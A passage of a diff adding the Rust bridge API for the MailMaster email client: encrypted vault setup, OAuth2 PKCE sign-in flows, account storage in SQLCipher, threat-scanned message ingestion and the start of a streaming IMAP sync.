@@ -1,0 +1,2427 @@
+//! Public Flutter Rust Bridge (FRB v2) API surface for MailMaster (`com.xtremission.mailmaster`).
+//!
+//! Security boundary rule:
+//! - Master keys, sealed passwords, OAuth access/refresh tokens, and Mailcow API keys
+//!   NEVER cross back to Flutter. Even during OAuth2 onboarding, tokens stay strictly
+//!   inside Rust memory under an ephemeral `pending_oauth_id` until sealed into SQLCipher.
+
+use crate::frb_generated::StreamSink;
+use core_crypto::MasterKey;
+use core_mailcow::{discover_mailcow_endpoints, run_live_diagnostics, MailcowApiClient};
+use core_mime::{html_to_plain_fallback, parse_email_bounded, preview_safe_document, sanitize_outgoing_html};
+use core_protocols::imap::{self, FetchedRawMessage, ImapAuth, ImapStreamChunk};
+use core_protocols::oauth2::{
+    self, OAuthProviderConfig, OAuthTokenBundle,
+};
+use core_protocols::remote_media;
+use core_protocols::smtp::{self, SmtpAuth};
+use core_security::analyze_message;
+use core_security::attachments::{cdr_transcode_image, export_with_motw, inspect_attachment};
+use core_storage::{
+    AccountRecord, AccountSecretsInput, EncryptedStore, FolderRow, MailRuleRow, MessageSummaryRow,
+};
+use serde::{Deserialize, Serialize};
+use std::collections::HashMap;
+use std::path::PathBuf;
+use std::sync::{Arc, Mutex, OnceLock, RwLock};
+use tokio::net::TcpListener;
+use uuid::Uuid;
+
+static STORE: OnceLock<RwLock<Option<Arc<EncryptedStore>>>> = OnceLock::new();
+static OAUTH_SESSIONS: OnceLock<Mutex<HashMap<String, PendingAuthSession>>> = OnceLock::new();
+static OAUTH_COMPLETED: OnceLock<Mutex<HashMap<String, CompletedOAuthMemory>>> = OnceLock::new();
+
+struct PendingAuthSession {
+    cfg: OAuthProviderConfig,
+    verifier: String,
+    state: String,
+    listener: Option<TcpListener>,
+}
+
+struct CompletedOAuthMemory {
+    cfg: OAuthProviderConfig,
+    tokens: OAuthTokenBundle,
+}
+
+fn store_cell() -> &'static RwLock<Option<Arc<EncryptedStore>>> {
+    STORE.get_or_init(|| RwLock::new(None))
+}
+
+fn sessions_map() -> &'static Mutex<HashMap<String, PendingAuthSession>> {
+    OAUTH_SESSIONS.get_or_init(|| Mutex::new(HashMap::new()))
+}
+
+fn completed_map() -> &'static Mutex<HashMap<String, CompletedOAuthMemory>> {
+    OAUTH_COMPLETED.get_or_init(|| Mutex::new(HashMap::new()))
+}
+
+fn get_store() -> Result<Arc<EncryptedStore>, String> {
+    let guard = store_cell()
+        .read()
+        .map_err(|_| "Vault state lock poisoned".to_owned())?;
+    guard
+        .as_ref()
+        .cloned()
+        .ok_or_else(|| "Encrypted vault is locked. Call init_vault() first.".to_owned())
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct EngineHealthDto {
+    pub app_id: String,
+    pub engine_version: String,
+    pub cipher_engine: String,
+    pub tls_engine: String,
+    pub vault_unlocked: bool,
+    pub account_count: u32,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct AccountDto {
+    pub id: String,
+    pub display_name: String,
+    pub email: String,
+    pub account_kind: String,
+    pub auth_method: String,
+    pub imap_host: String,
+    pub imap_port: u16,
+    pub imap_tls_mode: String,
+    pub smtp_host: String,
+    pub smtp_port: u16,
+    pub smtp_tls_mode: String,
+    pub username: String,
+    pub oauth_provider: Option<String>,
+    pub mailcow_base_url: Option<String>,
+    pub sieve_host: Option<String>,
+    pub sieve_port: Option<u16>,
+    pub caldav_url: Option<String>,
+    pub carddav_url: Option<String>,
+    pub pinned_spki_sha256: Option<String>,
+    pub trusted_authserv_id: Option<String>,
+    pub has_mailcow_api_key: bool,
+    pub has_oauth_tokens: bool,
+}
+
+impl From<AccountRecord> for AccountDto {
+    fn from(r: AccountRecord) -> Self {
+        Self {
+            id: r.id,
+            display_name: r.display_name,
+            email: r.email,
+            account_kind: r.account_kind,
+            auth_method: r.auth_method,
+            imap_host: r.imap_host,
+            imap_port: r.imap_port,
+            imap_tls_mode: r.imap_tls_mode,
+            smtp_host: r.smtp_host,
+            smtp_port: r.smtp_port,
+            smtp_tls_mode: r.smtp_tls_mode,
+            username: r.username,
+            oauth_provider: r.oauth_provider,
+            mailcow_base_url: r.mailcow_base_url,
+            sieve_host: r.sieve_host,
+            sieve_port: r.sieve_port,
+            caldav_url: r.caldav_url,
+            carddav_url: r.carddav_url,
+            pinned_spki_sha256: r.pinned_spki_sha256,
+            trusted_authserv_id: r.trusted_authserv_id,
+            has_mailcow_api_key: r.has_mailcow_api_key,
+            has_oauth_tokens: r.has_oauth_tokens,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct MessageSummaryDto {
+    pub id: String,
+    pub account_id: String,
+    pub folder_id: String,
+    pub imap_uid: u32,
+    pub subject: String,
+    pub from_display: String,
+    pub from_address: String,
+    pub date_unix: i64,
+    pub snippet: String,
+    pub is_read: bool,
+    pub is_starred: bool,
+    pub has_attachments: bool,
+    pub threat_level: String,
+    pub rspamd_score: Option<f64>,
+    pub e2ee_status: String,
+}
+
+impl From<MessageSummaryRow> for MessageSummaryDto {
+    fn from(r: MessageSummaryRow) -> Self {
+        Self {
+            id: r.id,
+            account_id: r.account_id,
+            folder_id: r.folder_id,
+            imap_uid: r.imap_uid,
+            subject: r.subject,
+            from_display: r.from_display,
+            from_address: r.from_address,
+            date_unix: r.date_unix,
+            snippet: r.snippet,
+            is_read: r.is_read,
+            is_starred: r.is_starred,
+            has_attachments: r.has_attachments,
+            threat_level: r.threat_level,
+            rspamd_score: r.rspamd_score,
+            e2ee_status: r.e2ee_status,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct MessageDetailDto {
+    pub id: String,
+    pub account_id: String,
+    pub folder_id: String,
+    pub imap_uid: u32,
+    pub subject: String,
+    pub from_display: String,
+    pub from_address: String,
+    pub reply_to: Option<String>,
+    pub to_addresses: Vec<String>,
+    pub cc_addresses: Vec<String>,
+    pub body_text: String,
+    pub safe_ast_json: String,
+    pub security_report_json: String,
+    pub is_read: bool,
+    pub is_starred: bool,
+    pub sender_images_allowed: bool,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct MailRuleDto {
+    pub id: String,
+    pub account_id: String,
+    pub name: String,
+    pub enabled: bool,
+    pub match_from: String,
+    pub match_to: String,
+    pub match_subject: String,
+    pub match_body: String,
+    pub only_with_attachments: bool,
+    pub action_move_folder: Option<String>,
+    pub action_mark_read: bool,
+    pub action_star: bool,
+    pub action_mark_spam: bool,
+    pub action_delete: bool,
+    pub priority: i64,
+}
+
+impl From<MailRuleRow> for MailRuleDto {
+    fn from(r: MailRuleRow) -> Self {
+        Self {
+            id: r.id,
+            account_id: r.account_id,
+            name: r.name,
+            enabled: r.enabled,
+            match_from: r.match_from,
+            match_to: r.match_to,
+            match_subject: r.match_subject,
+            match_body: r.match_body,
+            only_with_attachments: r.only_with_attachments,
+            action_move_folder: r.action_move_folder,
+            action_mark_read: r.action_mark_read,
+            action_star: r.action_star,
+            action_mark_spam: r.action_mark_spam,
+            action_delete: r.action_delete,
+            priority: r.priority,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct RuleExecutionDto {
+    pub matched_count: u32,
+    pub moved_count: u32,
+    pub flagged_count: u32,
+    pub summary: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct AttachmentPreviewDto {
+    pub filename: String,
+    pub mime_type: String,
+    pub size_bytes: u64,
+    /// `"image_png"` | `"text"` | `"binary"`
+    pub preview_kind: String,
+    pub png_bytes: Option<Vec<u8>>,
+    pub text_content: Option<String>,
+    pub risk_level: String,
+    pub blocked_by_default: bool,
+    pub findings: Vec<String>,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct ExportedAttachmentDto {
+    pub file_path: String,
+    pub filename: String,
+    pub mime_type: String,
+    pub size_bytes: u64,
+    pub motw_tagged: bool,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct FolderDto {
+    pub id: String,
+    pub account_id: String,
+    pub imap_name: String,
+    pub display_name: String,
+    pub role: String,
+    pub unread_count: i64,
+    pub total_count: i64,
+}
+
+impl From<FolderRow> for FolderDto {
+    fn from(f: FolderRow) -> Self {
+        Self {
+            id: f.id,
+            account_id: f.account_id,
+            imap_name: f.imap_name,
+            display_name: f.display_name,
+            role: f.role,
+            unread_count: f.unread_count,
+            total_count: f.total_count,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct SyncStreamEventDto {
+    pub event_kind: String, // "status" | "folders" | "message" | "done" | "error"
+    pub status_text: Option<String>,
+    pub message: Option<MessageSummaryDto>,
+    pub folders_count: u32,
+    pub headers_synced: u32,
+    pub bodies_synced: u32,
+    pub high_risk_flagged: u32,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct SyncOutcomeDto {
+    pub folders_synced: u32,
+    pub messages_synced: u32,
+    pub high_risk_flagged: u32,
+    pub inbox_folder_id: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct OAuthStartResultDto {
+    pub session_id: String,
+    pub authorize_url: String,
+    pub redirect_uri: String,
+    pub state: String,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct OAuthCompletedDto {
+    pub pending_oauth_id: String,
+    pub profile_email: Option<String>,
+    pub profile_name: Option<String>,
+    pub has_refresh_token: bool,
+    pub expires_at_unix: i64,
+}
+
+/// Return current Rust security engine status and vault lock state.
+pub fn health_check() -> EngineHealthDto {
+    let store_opt = store_cell().read().ok().and_then(|g| g.clone());
+    let (unlocked, count) = match store_opt {
+        Some(s) => (true, s.list_accounts().map(|a| a.len() as u32).unwrap_or(0)),
+        None => (false, 0),
+    };
+    EngineHealthDto {
+        app_id: "com.xtremission.mailmaster".into(),
+        engine_version: env!("CARGO_PKG_VERSION").into(),
+        cipher_engine: "SQLCipher 4.21 (LibTomCrypt) + XChaCha20-Poly1305 Vault".into(),
+        tls_engine: "rustls 0.23 (TLS 1.3/1.2 + ring + OAuth2 PKCE)".into(),
+        vault_unlocked: unlocked,
+        account_count: count,
+    }
+}
+
+/// Initialize or unlock the encrypted MailMaster vault inside `data_dir`.
+pub fn init_vault(
+    data_dir: String,
+    keystore_hex_key: Option<String>,
+    passphrase: Option<String>,
+) -> Result<EngineHealthDto, String> {
+    let root = PathBuf::from(&data_dir);
+    std::fs::create_dir_all(&root).map_err(|e| format!("Failed creating vault dir: {e}"))?;
+
+    let master_key = if let Some(hex_key) = keystore_hex_key.filter(|s| s.trim().len() == 64) {
+        let bytes = hex::decode(hex_key.trim()).map_err(|_| "Invalid hex keystore key".to_owned())?;
+        MasterKey::from_slice(&bytes).map_err(|e| e.to_string())?
+    } else if let Some(pw) = passphrase.filter(|s| !s.is_empty()) {
+        let salt_path = root.join("vault.salt");
+        let salt = if salt_path.is_file() {
+            std::fs::read(&salt_path).map_err(|e| e.to_string())?
+        } else {
+            let s = core_crypto::random_bytes(32);
+            std::fs::write(&salt_path, &s).map_err(|e| e.to_string())?;
+            s
+        };
+        MasterKey::derive_from_passphrase(pw.as_bytes(), &salt).map_err(|e| e.to_string())?
+    } else {
+        load_or_create_platform_key(&root)?
+    };
+
+    let store = EncryptedStore::open(&root, master_key).map_err(|e| e.to_string())?;
+    let mut guard = store_cell()
+        .write()
+        .map_err(|_| "Vault state lock poisoned".to_owned())?;
+    *guard = Some(Arc::new(store));
+    drop(guard);
+
+    Ok(health_check())
+}
+
+fn load_or_create_platform_key(root: &PathBuf) -> Result<MasterKey, String> {
+    #[cfg(windows)]
+    {
+        let dpapi_path = root.join("master.dpapi");
+        if dpapi_path.is_file() {
+            let protected = std::fs::read(&dpapi_path).map_err(|e| e.to_string())?;
+            let raw = core_crypto::platform_keystore::dpapi_unprotect(&protected)
+                .map_err(|e| e.to_string())?;
+            MasterKey::from_slice(&raw).map_err(|e| e.to_string())
+        } else {
+            let mk = MasterKey::generate();
+            let protected = core_crypto::platform_keystore::dpapi_protect(mk.as_bytes())
+                .map_err(|e| e.to_string())?;
+            std::fs::write(&dpapi_path, protected).map_err(|e| e.to_string())?;
+            Ok(mk)
+        }
+    }
+    #[cfg(not(windows))]
+    {
+        let key_path = root.join("master.key.hex");
+        if key_path.is_file() {
+            let hex_s = std::fs::read_to_string(&key_path).map_err(|e| e.to_string())?;
+            let bytes = hex::decode(hex_s.trim()).map_err(|e| e.to_string())?;
+            MasterKey::from_slice(&bytes).map_err(|e| e.to_string())
+        } else {
+            let mk = MasterKey::generate();
+            std::fs::write(&key_path, hex::encode(mk.as_bytes())).map_err(|e| e.to_string())?;
+            Ok(mk)
+        }
+    }
+}
+
+/// Return optional quick-setup service bookmarks (Google, Xtremission Portal, Custom Mailcow, Standard IMAP).
+/// Never includes personal user PII.
+pub fn get_service_bookmarks_json() -> String {
+    let presets = oauth2::service_bookmarks();
+    serde_json::to_string(&presets).unwrap_or_else(|_| "[]".into())
+}
+
+/// Auto-discover IMAP/SMTP settings for any email address via HTTPS Mozilla/RFC autoconfig XML.
+pub async fn discover_email_autoconfig_json(email: String) -> String {
+    let res = core_protocols::autoconfig::discover_email_autoconfig(&email).await;
+    serde_json::to_string(&res).unwrap_or_else(|_| "{}".into())
+}
+
+/// Discover OAuth2/OIDC endpoints for a portal URL (checks `/.well-known/openid-configuration`,
+/// falls back to Mailcow `/oauth/authorize`, `/oauth/token`, `/oauth/profile`).
+pub async fn discover_oauth_portal_json(base_url: String) -> Result<String, String> {
+    let (auth_url, token_url, userinfo_url) = oauth2::discover_oauth_portal(&base_url).await?;
+    let val = serde_json::json!({
+        "auth_url": auth_url,
+        "token_url": token_url,
+        "userinfo_url": userinfo_url,
+    });
+    Ok(val.to_string())
+}
+
+/// Start an RFC 8252 Desktop OAuth2 PKCE flow by binding a local `127.0.0.1` loopback callback server.
+#[allow(clippy::too_many_arguments)]
+pub async fn oauth_start_desktop_flow(
+    provider_id: String,
+    auth_url: String,
+    token_url: String,
+    userinfo_url: Option<String>,
+    client_id: String,
+    client_secret: Option<String>,
+    scopes: String,
+    sasl_mechanism: String,
+    login_hint: Option<String>,
+    preferred_port: Option<u16>,
+) -> Result<OAuthStartResultDto, String> {
+    let (listener, redirect_uri) = oauth2::bind_loopback_listener(preferred_port).await?;
+    let cfg = OAuthProviderConfig {
+        provider_id,
+        label: String::new(),
+        auth_url,
+        token_url,
+        userinfo_url,
+        client_id,
+        client_secret,
+        scopes,
+        redirect_uri: redirect_uri.clone(),
+        use_pkce: true,
+        sasl_mechanism,
+    };
+    let pkce = oauth2::build_authorize_session(&cfg, login_hint.as_deref())?;
+    let session_id = Uuid::new_v4().to_string();
+
+    let mut map = sessions_map()
+        .lock()
+        .map_err(|_| "OAuth session map poisoned".to_owned())?;
+    map.insert(
+        session_id.clone(),
+        PendingAuthSession {
+            cfg,
+            verifier: pkce.verifier,
+            state: pkce.state.clone(),
+            listener: Some(listener),
+        },
+    );
+
+    Ok(OAuthStartResultDto {
+        session_id,
+        authorize_url: pkce.authorize_url,
+        redirect_uri,
+        state: pkce.state,
+    })
+}
+
+/// Wait for the browser redirect on the loopback server started by `oauth_start_desktop_flow`,
+/// exchange the code + PKCE verifier, fetch profile info, and hold tokens strictly in Rust memory.
+pub async fn oauth_await_desktop_flow(session_id: String) -> Result<OAuthCompletedDto, String> {
+    let pending = {
+        let mut map = sessions_map()
+            .lock()
+            .map_err(|_| "OAuth session map poisoned".to_owned())?;
+        map.remove(&session_id)
+            .ok_or_else(|| "OAuth session not found or already completed".to_owned())?
+    };
+
+    let listener = pending
+        .listener
+        .ok_or_else(|| "Session has no desktop loopback listener".to_owned())?;
+    let code = oauth2::await_loopback_code(listener, &pending.state, 180).await?;
+    let tokens = oauth2::exchange_authorization_code(&pending.cfg, &code, &pending.verifier).await?;
+    store_completed_oauth(pending.cfg, tokens)
+}
+
+/// Start an Android / custom-scheme (`com.xtremission.mailmaster:/oauth2redirect`) or manual OAuth2 PKCE flow.
+#[allow(clippy::too_many_arguments)]
+pub fn oauth_start_mobile_flow(
+    provider_id: String,
+    auth_url: String,
+    token_url: String,
+    userinfo_url: Option<String>,
+    client_id: String,
+    client_secret: Option<String>,
+    scopes: String,
+    sasl_mechanism: String,
+    redirect_uri: Option<String>,
+    login_hint: Option<String>,
+) -> Result<OAuthStartResultDto, String> {
+    let ruri = redirect_uri
+        .filter(|s| !s.trim().is_empty())
+        .unwrap_or_else(|| oauth2::ANDROID_OAUTH_REDIRECT_URI.to_owned());
+    let cfg = OAuthProviderConfig {
+        provider_id,
+        label: String::new(),
+        auth_url,
+        token_url,
+        userinfo_url,
+        client_id,
+        client_secret,
+        scopes,
+        redirect_uri: ruri.clone(),
+        use_pkce: true,
+        sasl_mechanism,
+    };
+    let pkce = oauth2::build_authorize_session(&cfg, login_hint.as_deref())?;
+    let session_id = Uuid::new_v4().to_string();
+
+    let mut map = sessions_map()
+        .lock()
+        .map_err(|_| "OAuth session map poisoned".to_owned())?;
+    map.insert(
+        session_id.clone(),
+        PendingAuthSession {
+            cfg,
+            verifier: pkce.verifier,
+            state: pkce.state.clone(),
+            listener: None,
+        },
+    );
+
+    Ok(OAuthStartResultDto {
+        session_id,
+        authorize_url: pkce.authorize_url,
+        redirect_uri: ruri,
+        state: pkce.state,
+    })
+}
+
+/// Complete an Android deep-link or manually pasted OAuth2 callback URI.
+pub async fn oauth_complete_callback_flow(
+    session_id: String,
+    callback_uri: String,
+) -> Result<OAuthCompletedDto, String> {
+    let pending = {
+        let mut map = sessions_map()
+            .lock()
+            .map_err(|_| "OAuth session map poisoned".to_owned())?;
+        map.remove(&session_id)
+            .ok_or_else(|| "OAuth session not found or already completed".to_owned())?
+    };
+
+    let code = oauth2::extract_code_from_callback(&callback_uri, &pending.state)?;
+    let tokens = oauth2::exchange_authorization_code(&pending.cfg, &code, &pending.verifier).await?;
+    store_completed_oauth(pending.cfg, tokens)
+}
+
+fn store_completed_oauth(
+    cfg: OAuthProviderConfig,
+    tokens: OAuthTokenBundle,
+) -> Result<OAuthCompletedDto, String> {
+    let dto = OAuthCompletedDto {
+        pending_oauth_id: Uuid::new_v4().to_string(),
+        profile_email: tokens.profile_email.clone(),
+        profile_name: tokens.profile_name.clone(),
+        has_refresh_token: tokens.refresh_token.is_some(),
+        expires_at_unix: tokens.expires_at_unix,
+    };
+    let mut cmap = completed_map()
+        .lock()
+        .map_err(|_| "OAuth completed map poisoned".to_owned())?;
+    cmap.insert(dto.pending_oauth_id.clone(), CompletedOAuthMemory { cfg, tokens });
+    Ok(dto)
+}
+
+/// Auto-discover Mailcow endpoints from hostname & email (returns JSON DTO).
+pub fn discover_mailcow_json(hostname: String, email: String) -> String {
+    let cfg = discover_mailcow_endpoints(&hostname, &email);
+    serde_json::to_string(&cfg).unwrap_or_else(|_| "{}".into())
+}
+
+/// Run live TLS + HTTPS 443 + IMAPS 993 + SMTPS 465 + ManageSieve 4190 diagnostics (returns JSON).
+pub async fn run_live_mailcow_diagnostics_json(
+    hostname: String,
+    username: Option<String>,
+    password: Option<String>,
+    pinned_cert_sha256: Option<String>,
+) -> String {
+    let diag = run_live_diagnostics(
+        &hostname,
+        username.as_deref(),
+        password.as_deref(),
+        pinned_cert_sha256,
+    )
+    .await;
+    serde_json::to_string(&diag).unwrap_or_else(|_| "{}".into())
+}
+
+/// Save a Mailcow, Google OAuth2, Xtremission OAuth2, or standard IMAP account into SQLCipher.
+/// If `pending_oauth_id` is supplied, its Rust-held OAuth tokens are sealed straight into the DB.
+#[allow(clippy::too_many_arguments)]
+pub fn save_account(
+    display_name: String,
+    email: String,
+    account_kind: String,
+    auth_method: String,
+    imap_host: String,
+    imap_port: u16,
+    imap_tls_mode: String,
+    smtp_host: String,
+    smtp_port: u16,
+    smtp_tls_mode: String,
+    username: String,
+    password: String,
+    mailcow_base_url: Option<String>,
+    mailcow_api_key: Option<String>,
+    pinned_spki_sha256: Option<String>,
+    pending_oauth_id: Option<String>,
+) -> Result<AccountDto, String> {
+    let store = get_store()?;
+    let clean_email = email.trim().to_ascii_lowercase();
+    let id = store
+        .find_account_id_by_email(&clean_email)
+        .map_err(|e| e.to_string())?
+        .unwrap_or_else(|| Uuid::new_v4().to_string());
+    let trusted_auth = Some(imap_host.trim().to_ascii_lowercase());
+    let (sieve_host, sieve_port, caldav, carddav) = if account_kind == "mailcow" {
+        let d = discover_mailcow_endpoints(&imap_host, &clean_email);
+        (
+            Some(d.sieve_host),
+            Some(d.sieve_port),
+            Some(d.caldav_url),
+            Some(d.carddav_url),
+        )
+    } else {
+        (None, None, None, None)
+    };
+
+    let completed_oauth = if let Some(pid) = pending_oauth_id.filter(|s| !s.trim().is_empty()) {
+        let mut cmap = completed_map()
+            .lock()
+            .map_err(|_| "OAuth completed map poisoned".to_owned())?;
+        cmap.remove(&pid)
+    } else {
+        None
+    };
+
+    let has_oauth_tokens = completed_oauth.is_some();
+    let rec = AccountRecord {
+        id: id.clone(),
+        display_name,
+        email: clean_email,
+        account_kind,
+        auth_method,
+        imap_host: imap_host.trim().to_owned(),
+        imap_port,
+        imap_tls_mode,
+        smtp_host: smtp_host.trim().to_owned(),
+        smtp_port,
+        smtp_tls_mode,
+        username: username.trim().to_owned(),
+        oauth_provider: completed_oauth.as_ref().map(|o| o.cfg.provider_id.clone()),
+        oauth_auth_url: completed_oauth.as_ref().map(|o| o.cfg.auth_url.clone()),
+        oauth_token_url: completed_oauth.as_ref().map(|o| o.cfg.token_url.clone()),
+        oauth_userinfo_url: completed_oauth.as_ref().and_then(|o| o.cfg.userinfo_url.clone()),
+        oauth_client_id: completed_oauth.as_ref().map(|o| o.cfg.client_id.clone()),
+        oauth_scopes: completed_oauth.as_ref().map(|o| o.cfg.scopes.clone()),
+        oauth_sasl_mechanism: completed_oauth
+            .as_ref()
+            .map(|o| o.cfg.sasl_mechanism.clone())
+            .unwrap_or_else(|| "xoauth2".into()),
+        oauth_expires_at: completed_oauth.as_ref().map(|o| o.tokens.expires_at_unix),
+        mailcow_base_url,
+        sieve_host,
+        sieve_port,
+        caldav_url: caldav,
+        carddav_url: carddav,
+        pinned_spki_sha256,
+        trusted_authserv_id: trusted_auth,
+        has_mailcow_api_key: mailcow_api_key.as_ref().is_some_and(|k| !k.trim().is_empty()),
+        has_oauth_tokens,
+    };
+
+    store
+        .upsert_account(
+            &rec,
+            AccountSecretsInput {
+                password: if password.is_empty() { None } else { Some(&password) },
+                mailcow_api_key: mailcow_api_key.as_deref(),
+                oauth_client_secret: completed_oauth
+                    .as_ref()
+                    .and_then(|o| o.cfg.client_secret.as_deref()),
+                oauth_access_token: completed_oauth
+                    .as_ref()
+                    .map(|o| o.tokens.access_token.as_str()),
+                oauth_refresh_token: completed_oauth
+                    .as_ref()
+                    .and_then(|o| o.tokens.refresh_token.as_deref()),
+            },
+        )
+        .map_err(|e| e.to_string())?;
+
+    let inbox_id = format!("{id}:INBOX");
+    store
+        .upsert_folder(&inbox_id, &id, "INBOX", "Inbox", "inbox", 0, 0)
+        .map_err(|e| e.to_string())?;
+
+    Ok(rec.into())
+}
+
+pub fn list_accounts() -> Result<Vec<AccountDto>, String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    Ok(accounts.into_iter().map(Into::into).collect())
+}
+
+pub fn list_account_folders(account_id: String) -> Result<Vec<FolderDto>, String> {
+    let store = get_store()?;
+    let folders = store.list_folders(&account_id).map_err(|e| e.to_string())?;
+    Ok(folders.into_iter().map(Into::into).collect())
+}
+
+/// Helper that parses a raw RFC 5322 (or header-only) message, runs threat analysis,
+/// persists into SQLCipher + EncryptedBlobVault, and returns the live `MessageSummaryDto`.
+fn ingest_raw_message(
+    store: &EncryptedStore,
+    acc: &AccountRecord,
+    folder_name: &str,
+    folder_id: &str,
+    protected_domains: &[String],
+    raw: &FetchedRawMessage,
+    store_raw_blob: bool,
+) -> Result<(MessageSummaryDto, bool), String> {
+    let parsed = parse_email_bounded(&raw.raw_rfc822).map_err(|e| e.to_string())?;
+    let from_addr = parsed
+        .from
+        .first()
+        .map(|a| a.address.as_str())
+        .unwrap_or("");
+    let from_disp = parsed
+        .from
+        .first()
+        .map(|a| a.display_name.as_str())
+        .filter(|s| !s.is_empty())
+        .unwrap_or(from_addr);
+    let known = store.is_known_contact(from_addr).unwrap_or(false);
+    let report = analyze_message(
+        &parsed,
+        acc.trusted_authserv_id.as_deref(),
+        known,
+        protected_domains,
+    );
+    let e2ee = core_e2ee::inspect_e2ee(&parsed);
+    let is_high_risk = report.overall_level >= core_security::ThreatLevel::High;
+
+    let raw_blob = if store_raw_blob {
+        store
+            .store_quarantine_blob("raw_eml", &raw.raw_rfc822)
+            .ok()
+            .map(|m| m.blob_id)
+    } else {
+        None
+    };
+
+    let msg_id = format!("{}:{}:{}", acc.id, folder_name, raw.uid);
+    let safe_ast_json = serde_json::to_string(&parsed.safe_doc).unwrap_or_else(|_| "{}".into());
+    let report_json = serde_json::to_string(&report).unwrap_or_else(|_| "{}".into());
+    let to_json = serde_json::to_string(&parsed.to).unwrap_or_else(|_| "[]".into());
+    let cc_json = serde_json::to_string(&parsed.cc).unwrap_or_else(|_| "[]".into());
+    let reply_to = parsed.reply_to.first().map(|a| a.address.as_str());
+    let rspamd_score = report.rspamd.as_ref().map(|r| r.score);
+
+    let effective_date_unix = match (parsed.has_date_header, parsed.date_unix, raw.internal_date_unix) {
+        // Clamp wildly future-dated spam Date: headers (>24h ahead of server INTERNALDATE)
+        (true, d, Some(internal)) if d > internal + 86_400 => internal,
+        (true, d, _) if d > 0 => d,
+        // Missing Date: header (e.g. automated UniFi Access digests) -> authoritative IMAP INTERNALDATE
+        (false, _, Some(internal)) => internal,
+        // Offline / raw EML fallback to Received: header timestamp (or 0, never Utc::now())
+        (false, d, None) => d,
+        (_, _, Some(internal)) => internal,
+        _ => 0,
+    };
+
+    store
+        .upsert_message(
+            &msg_id,
+            &acc.id,
+            folder_id,
+            raw.uid,
+            &parsed.subject,
+            from_disp,
+            from_addr,
+            reply_to,
+            &to_json,
+            &cc_json,
+            effective_date_unix,
+            &parsed.snippet,
+            &parsed.plain_text,
+            &safe_ast_json,
+            raw_blob.as_deref(),
+            raw.is_read,
+            !parsed.attachments.is_empty(),
+            !parsed.safe_doc.blocked_remote_urls.is_empty(),
+            parsed.safe_doc.trackers.len() as i64,
+            report.overall_level.as_str(),
+            &report_json,
+            rspamd_score,
+        )
+        .map_err(|e| e.to_string())?;
+
+    let summary = MessageSummaryDto {
+        id: msg_id,
+        account_id: acc.id.clone(),
+        folder_id: folder_id.to_owned(),
+        imap_uid: raw.uid,
+        subject: parsed.subject,
+        from_display: from_disp.to_owned(),
+        from_address: from_addr.to_owned(),
+        date_unix: effective_date_unix,
+        snippet: if parsed.snippet.is_empty() && !store_raw_blob {
+            "Loading full body…".into()
+        } else {
+            parsed.snippet
+        },
+        is_read: raw.is_read,
+        is_starred: raw.is_flagged,
+        has_attachments: !parsed.attachments.is_empty(),
+        threat_level: report.overall_level.as_str().to_owned(),
+        rspamd_score,
+        e2ee_status: e2ee.protocol,
+    };
+    Ok((summary, is_high_risk))
+}
+
+/// Read the user's persisted mailbox sync window in days (`0` = Entire Mailbox, default `90` = 3 Months).
+pub fn get_sync_window_days() -> Result<u32, String> {
+    let store = get_store()?;
+    let val = store
+        .get_setting("sync_window_days")
+        .map_err(|e| e.to_string())?;
+    Ok(val.and_then(|s| s.parse::<u32>().ok()).unwrap_or(90))
+}
+
+/// Persist the user's mailbox sync window in days (`0` = Entire Mailbox, `30`/`90`/`180`/`365` = rolling window).
+pub fn set_sync_window_days(days: u32) -> Result<u32, String> {
+    let store = get_store()?;
+    store
+        .set_setting("sync_window_days", &days.to_string())
+        .map_err(|e| e.to_string())?;
+    Ok(days)
+}
+
+/// Real-time 2-pass streaming IMAP sync pushing folders, sub-second headers (for either a time window
+/// like 90 days or `0` = Entire Mailbox), and newest-first threat-scanned bodies via `StreamSink`.
+pub async fn stream_sync_account_folder(
+    account_id: String,
+    folder_name: String,
+    sync_window_days: u32,
+    body_limit: u32,
+    sink: StreamSink<SyncStreamEventDto>,
+) -> Result<(), String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    let acc = accounts
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| format!("Account not found: {account_id}"))?;
+    let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
+
+    let folder_id = format!("{}:{}", acc.id, folder_name);
+    let skip_header_uids = store
+        .list_folder_all_uids(&folder_id)
+        .unwrap_or_default();
+
+    // One-time ultra-fast `(UID INTERNALDATE)` repair for already-cached rows created by earlier versions
+    // where dateless emails (e.g. UniFi Access digests) had been stamped with `Utc::now()`.
+    let repair_key = format!("date_repair_v1:{folder_id}");
+    if !skip_header_uids.is_empty()
+        && store.get_setting(&repair_key).ok().flatten().is_none()
+    {
+        let _ = sink.add(SyncStreamEventDto {
+            event_kind: "status".into(),
+            status_text: Some(format!("Repairing timestamps in {folder_name} via IMAP INTERNALDATE…")),
+            message: None,
+            folders_count: 0,
+            headers_synced: 0,
+            bodies_synced: 0,
+            high_risk_flagged: 0,
+        });
+        let cached_uids: Vec<u32> = skip_header_uids.iter().copied().collect();
+        if let Ok(uid_dates) = imap::fetch_uid_internal_dates(
+            &acc.imap_host,
+            acc.imap_port,
+            &acc.username,
+            &imap_auth,
+            &folder_name,
+            &cached_uids,
+            acc.pinned_spki_sha256.clone(),
+        )
+        .await
+        {
+            let _ = store.repair_folder_dates_from_internal_dates(&folder_id, &uid_dates);
+            let _ = store.set_setting(&repair_key, "1");
+        }
+    }
+
+    let skip_body_uids = store
